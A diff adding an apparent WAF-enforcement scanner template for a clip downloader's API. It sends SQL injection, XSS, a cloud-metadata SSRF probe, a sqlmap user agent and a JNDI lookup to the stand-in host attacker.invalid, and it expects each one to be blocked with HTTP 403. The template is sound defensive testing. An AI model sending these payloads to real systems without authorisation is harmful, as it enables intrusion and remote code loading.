@@ -1,0 +1,44 @@
+id: clip-edge-waf-bypass-check
+
+info:
+  name: Clip Downloader - Edge Layer 7 WAF Rule Enforcement Check
+  author: clip-downloader-security
+  severity: high
+  description: >
+    Verifies that the edge Layer 7 WAF actively blocks SQL injection, XSS,
+    SSRF cloud metadata probes, JNDI injection, and known exploit scanners with HTTP 403.
+  tags: clip-downloader,waf,sqli,xss,ssrf
+
+http:
+  - raw:
+      - |
+        POST /api/validate HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        User-Agent: Mozilla/5.0 ClipWafAudit/1.0
+
+        {"key":"CD-probe' UNION SELECT * FROM licenses --","deviceId":"aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"}
+      - |
+        POST /api/validate HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        User-Agent: Mozilla/5.0 ClipWafAudit/1.0
+
+        {"key":"<script>alert(1)</script>","deviceId":"aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"}
+      - |
+        GET /api/public/site?country=US&next=http://169.254.169.254/latest/meta-data/ HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: Mozilla/5.0 ClipWafAudit/1.0
+      - |
+        GET /api/public/site HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: sqlmap/1.8.4#stable
+      - |
+        GET /api/public/site HTTP/1.1
+        Host: {{Hostname}}
+        User-Agent: ${jndi:ldap://attacker.invalid/a}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - "status_code != 403"
